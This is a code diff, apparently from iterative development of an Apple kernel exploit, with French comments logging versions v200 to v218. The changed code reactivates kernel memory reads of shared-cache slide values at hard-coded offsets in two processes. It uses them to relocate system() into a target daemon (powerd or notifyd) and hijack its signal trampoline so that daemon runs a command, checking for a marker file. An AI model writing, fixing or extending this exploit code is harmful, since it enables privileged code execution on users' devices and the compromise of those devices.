@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v217): un fil arme, arret au premier eligible, cible notifyd =====
+        // ===== S39 (v218): lectures de slide reactives, verification de l'adresse =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2434,11 +2434,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // v205 : plus de lecture de slide.  Les deux slides sont
                     // egaux (mesure v194 et v203), donc l'adresse locale de
                     // creat est valable telle quelle dans powerd.
-                    uint64_t mySlide = 1, tgSlide = 1;
-                    int s1 = KRWStatusOK;
-                    int s2 = KRWStatusOK;
+                    uint64_t mySlide = 0, tgSlide = 0;
+                    int s1 = rK(p + 0x768 + 0x644, &mySlide, 8);
+                    int s2 = rK(dp + 0x768 + 0x644, &tgSlide, 8);
                     b1bOps += 2;
                     uint64_t targetSystem = systemAddr;
+                    b1bOps += 2;
                     if (s1 == KRWStatusOK && s2 == KRWStatusOK &&
                         mySlide != 0 && tgSlide != 0 && mySlide != tgSlide) {
                         targetSystem = systemAddr - mySlide + tgSlide;
@@ -2511,6 +2512,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // ps_sigact/ps_trampact pose sans charge utile ferait
                     // v217 : second fil supprime.  L'ANE s'epuise vers 30
                     // operations et l'enumeration de trois fils en coute 29.
+        //
+        // v218 : v217b tentative 1 a livre (livre=1 a t=15 s) mais le temoin
+        // /private/var/tmp/T n'a pas ete cree.  Deux causes possibles :
+        // l'adresse du trampoline (les lectures de slide ont ete supprimees en
+        // v205, donc on ne verifie plus que le cache partage est a la meme
+        // adresse dans la cible), ou un refus d'ecriture de notifyd.  On
+        // reactive les lectures : 2 operations, et c'est le controle le plus
+        // discriminant.
                     // Un seul fil arme, arret au premier eligible.
                     // appeler system() avec une chaine invalide.
                     if (nW < nq || wTramp0 != KRWStatusOK ||
